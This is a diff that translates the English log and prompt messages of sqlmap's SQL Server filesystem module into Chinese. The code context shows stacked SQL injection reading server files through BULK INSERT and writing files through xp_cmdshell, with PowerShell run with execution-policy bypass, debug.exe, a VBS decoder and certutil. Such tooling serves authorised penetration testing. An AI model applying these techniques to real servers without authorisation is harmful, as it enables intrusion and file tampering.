@@ -68,11 +68,11 @@ class Filesystem(GenericFilesystem):
         chunkName = randomStr(lowercase=True)
         fileScrLines = self._dataToScr(fileContent, chunkName)
 
-        logger.debug("uploading debug script to %s\\%s, please wait.." % (tmpPath, randScr))
+        logger.debug("正在将调试脚本上传到 %s\\%s，请稍候.." % (tmpPath, randScr))
 
         self.xpCmdshellWriteFile(fileScrLines, tmpPath, randScr)
 
-        logger.debug("generating chunk file %s\\%s from debug script %s" % (tmpPath, chunkName, randScr))
+        logger.debug("正在生成分块文件 %s\\%s，来自调试脚本 %s" % (tmpPath, chunkName, randScr))
 
         commands = (
             "cd \"%s\"" % tmpPath,
@@ -86,7 +86,7 @@ class Filesystem(GenericFilesystem):
 
     def stackedReadFile(self, remoteFile):
         if not kb.bruteMode:
-            infoMsg = "fetching file: '%s'" % remoteFile
+            infoMsg = "正在获取文件: '%s'" % remoteFile
             logger.info(infoMsg)
 
         result = []
@@ -97,7 +97,7 @@ class Filesystem(GenericFilesystem):
         inject.goStacked("DROP TABLE %s" % hexTbl)
         inject.goStacked("CREATE TABLE %s(id INT IDENTITY(1, 1) PRIMARY KEY, %s %s)" % (hexTbl, self.tblField, "VARCHAR(4096)"))
 
-        logger.debug("loading the content of file '%s' into support table" % remoteFile)
+        logger.debug("正在将文件 '%s' 的内容加载到支持表" % remoteFile)
         inject.goStacked("BULK INSERT %s FROM '%s' WITH (CODEPAGE='RAW', FIELDTERMINATOR='%s', ROWTERMINATOR='%s')" % (txtTbl, remoteFile, randomStr(10), randomStr(10)), silent=True)
 
         # Reference: https://web.archive.org/web/20120211184457/http://support.microsoft.com/kb/104829
@@ -150,8 +150,8 @@ class Filesystem(GenericFilesystem):
             count = inject.getValue("SELECT COUNT(*) FROM %s" % (hexTbl), resumeValue=False, expected=EXPECTED.INT, charsetType=CHARSET_TYPE.DIGITS)
 
             if not isNumPosStrValue(count):
-                errMsg = "unable to retrieve the content of the "
-                errMsg += "file '%s'" % remoteFile
+                errMsg = "无法获取内容，关于 "
+                errMsg += "文件 '%s'" % remoteFile
                 raise SqlmapNoneDataException(errMsg)
 
             indexRange = getLimitRange(count)
@@ -165,13 +165,13 @@ class Filesystem(GenericFilesystem):
         return result
 
     def unionWriteFile(self, localFile, remoteFile, fileType, forceCheck=False):
-        errMsg = "Microsoft SQL Server does not support file upload with "
-        errMsg += "UNION query SQL injection technique"
+        errMsg = "Microsoft SQL Server 不支持使用 "
+        errMsg += "UNION 查询 SQL 注入技术"
         raise SqlmapUnsupportedFeatureException(errMsg)
 
     def _stackedWriteFilePS(self, tmpPath, localFileContent, remoteFile, fileType):
-        infoMsg = "using PowerShell to write the %s file content " % fileType
-        infoMsg += "to file '%s'" % remoteFile
+        infoMsg = "正在使用 PowerShell 写入 %s 文件内容 " % fileType
+        infoMsg += "到文件 '%s'" % remoteFile
         logger.info(infoMsg)
 
         encodedFileContent = encodeBase64(localFileContent, binary=False)
@@ -184,7 +184,7 @@ class Filesystem(GenericFilesystem):
         localFileSize = len(encodedFileContent)
         chunkMaxSize = 1024
 
-        logger.debug("uploading the base64-encoded file to %s, please wait.." % encodedBase64FilePath)
+        logger.debug("正在将 base64 编码的文件上传到 %s，请稍候.." % encodedBase64FilePath)
 
         for i in xrange(0, localFileSize, chunkMaxSize):
             wEncodedChunk = encodedFileContent[i:i + chunkMaxSize]
@@ -195,10 +195,10 @@ class Filesystem(GenericFilesystem):
         psString += "[System.Convert]::FromBase64String($Base64); Set-Content "
         psString += "-Path \"%s\" -Value $Content -Encoding Byte" % remoteFile
 
-        logger.debug("uploading the PowerShell base64-decoding script to %s" % randPSScriptPath)
+        logger.debug("正在将 PowerShell base64 解码脚本上传到 %s" % randPSScriptPath)
         self.xpCmdshellWriteFile(psString, tmpPath, randPSScript)
 
-        logger.debug("executing the PowerShell base64-decoding script to write the %s file, please wait.." % remoteFile)
+        logger.debug("正在执行 PowerShell base64 解码脚本以写入 %s 文件，请稍候.." % remoteFile)
 
         commands = (
             "powershell -ExecutionPolicy ByPass -File \"%s\"" % randPSScriptPath,
@@ -209,8 +209,8 @@ class Filesystem(GenericFilesystem):
         self.execCmd(" & ".join(command for command in commands))
 
     def _stackedWriteFileDebugExe(self, tmpPath, localFile, localFileContent, remoteFile, fileType):
-        infoMsg = "using debug.exe to write the %s " % fileType
-        infoMsg += "file content to file '%s', please wait.." % remoteFile
+        infoMsg = "正在使用 debug.exe 写入 %s " % fileType
+        infoMsg += "文件内容到文件 '%s'，请稍候.." % remoteFile
         logger.info(infoMsg)
 
         remoteFileName = ntpath.basename(remoteFile)
@@ -221,8 +221,8 @@ class Filesystem(GenericFilesystem):
         if localFileSize < debugSize:
             chunkName = self._updateDestChunk(localFileContent, tmpPath)
 
-            debugMsg = "renaming chunk file %s\\%s to %s " % (tmpPath, chunkName, fileType)
-            debugMsg += "file %s\\%s and moving it to %s" % (tmpPath, remoteFileName, remoteFile)
+            debugMsg = "正在将分块文件 %s\\%s 重命名为 %s " % (tmpPath, chunkName, fileType)
+            debugMsg += "文件 %s\\%s 并将其移动到 %s" % (tmpPath, remoteFileName, remoteFile)
             logger.debug(debugMsg)
 
             commands = (
@@ -233,10 +233,10 @@ class Filesystem(GenericFilesystem):
 
             self.execCmd(" & ".join(command for command in commands))
         else:
-            debugMsg = "the file is larger than %d bytes. " % debugSize
-            debugMsg += "sqlmap will split it into chunks locally, upload "
-            debugMsg += "it chunk by chunk and recreate the original file "
-            debugMsg += "on the server, please wait.."
+            debugMsg = "文件大于 %d 字节。 " % debugSize
+            debugMsg += "sqlmap 将在本地把它分成数据块并上传 "
+            debugMsg += "它，逐块并重建原始文件 "
+            debugMsg += "在服务器上，请稍候.."
             logger.debug(debugMsg)
 
             for i in xrange(0, localFileSize, debugSize):
@@ -244,10 +244,10 @@ class Filesystem(GenericFilesystem):
                 chunkName = self._updateDestChunk(localFileChunk, tmpPath)
 
                 if i == 0:
-                    debugMsg = "renaming chunk "
+                    debugMsg = "正在重命名数据块 "
                     copyCmd = "ren %s %s" % (chunkName, remoteFileName)
                 else:
-                    debugMsg = "appending chunk "
+                    debugMsg = "正在追加数据块 "
                     copyCmd = "copy /B /Y %s+%s %s" % (remoteFileName, chunkName, remoteFileName)
 
                 debugMsg += "%s\\%s to %s file %s\\%s" % (tmpPath, chunkName, fileType, tmpPath, remoteFileName)
@@ -261,7 +261,7 @@ class Filesystem(GenericFilesystem):
 
                 self.execCmd(" & ".join(command for command in commands))
 
-            logger.debug("moving %s file %s to %s" % (fileType, sFile, remoteFile))
+            logger.debug("正在将 %s 文件 %s 移动到 %s" % (fileType, sFile, remoteFile))
 
             commands = (
                 "cd \"%s\"" % tmpPath,
@@ -271,8 +271,8 @@ class Filesystem(GenericFilesystem):
             self.execCmd(" & ".join(command for command in commands))
 
     def _stackedWriteFileVbs(self, tmpPath, localFileContent, remoteFile, fileType):
-        infoMsg = "using a custom visual basic script to write the "
-        infoMsg += "%s file content to file '%s', please wait.." % (fileType, remoteFile)
+        infoMsg = "正在使用自定义 visual basic 脚本写入 "
+        infoMsg += "%s 文件内容至文件 '%s'，请稍候.." % (fileType, remoteFile)
         logger.info(infoMsg)
 
         randVbs = "tmps%s.vbs" % randomStr(lowercase=True)
@@ -338,11 +338,11 @@ class Filesystem(GenericFilesystem):
         vbs = vbs.replace("    ", "")
         encodedFileContent = encodeBase64(localFileContent, binary=False)
 
-        logger.debug("uploading the file base64-encoded content to %s, please wait.." % randFilePath)
+        logger.debug("正在将文件的 base64 编码内容上传到 %s，请稍候.." % randFilePath)
 
         self.xpCmdshellWriteFile(encodedFileContent, tmpPath, randFile)
 
-        logger.debug("uploading a visual basic decoder stub %s\\%s, please wait.." % (tmpPath, randVbs))
+        logger.debug("正在上传 visual basic 解码器存根 %s\\%s，请稍候.." % (tmpPath, randVbs))
 
         self.xpCmdshellWriteFile(vbs, tmpPath, randVbs)
 
@@ -356,8 +356,8 @@ class Filesystem(GenericFilesystem):
         self.execCmd(" & ".join(command for command in commands))
 
     def _stackedWriteFileCertutilExe(self, tmpPath, localFile, localFileContent, remoteFile, fileType):
-        infoMsg = "using certutil.exe to write the %s " % fileType
-        infoMsg += "file content to file '%s', please wait.." % remoteFile
+        infoMsg = "正在使用 certutil.exe 写入 %s " % fileType
+        infoMsg += "文件内容到文件 '%s'，请稍候.." % remoteFile
         logger.info(infoMsg)
 
         chunkMaxSize = 500
@@ -369,11 +369,11 @@ class Filesystem(GenericFilesystem):
 
         splittedEncodedFileContent = '\n'.join([encodedFileContent[i:i + chunkMaxSize] for i in xrange(0, len(encodedFileContent), chunkMaxSize)])
 
-        logger.debug("uploading the file base64-encoded content to %s, please wait.." % randFilePath)
+        logger.debug("正在将文件的 base64 编码内容上传到 %s，请稍候.." % randFilePath)
 
         self.xpCmdshellWriteFile(splittedEncodedFileContent, tmpPath, randFile)
 
-        logger.debug("decoding the file to %s.." % remoteFile)
+        logger.debug("正在将文件解码为 %s.." % remoteFile)
 
         commands = (
             "cd \"%s\"" % tmpPath,
@@ -400,24 +400,24 @@ class Filesystem(GenericFilesystem):
         written = self.askCheckWrittenFile(localFile, remoteFile, forceCheck)
 
         if written is False:
-            message = "do you want to try to upload the file with "
-            message += "the custom Visual Basic script technique? [Y/n] "
+            message = "你想尝试用 "
+            message += "自定义 Visual Basic 脚本技术上传文件吗？[Y/n] "
 
             if readInput(message, default='Y', boolean=True):
                 self._stackedWriteFileVbs(tmpPath, localFileContent, remoteFile, fileType)
                 written = self.askCheckWrittenFile(localFile, remoteFile, forceCheck)
 
         if written is False:
-            message = "do you want to try to upload the file with "
-            message += "the built-in debug.exe technique? [Y/n] "
+            message = "你想尝试用 "
+            message += "内置的 debug.exe 技术上传文件吗？[Y/n] "
 
             if readInput(message, default='Y', boolean=True):
                 self._stackedWriteFileDebugExe(tmpPath, localFile, localFileContent, remoteFile, fileType)
                 written = self.askCheckWrittenFile(localFile, remoteFile, forceCheck)
 
         if written is False:
-            message = "do you want to try to upload the file with "
-            message += "the built-in certutil.exe technique? [Y/n] "
+            message = "你想尝试用 "
+            message += "内置的 certutil.exe 技术上传文件吗？[Y/n] "
 
             if readInput(message, default='Y', boolean=True):
                 self._stackedWriteFileCertutilExe(tmpPath, localFile, localFileContent, remoteFile, fileType)
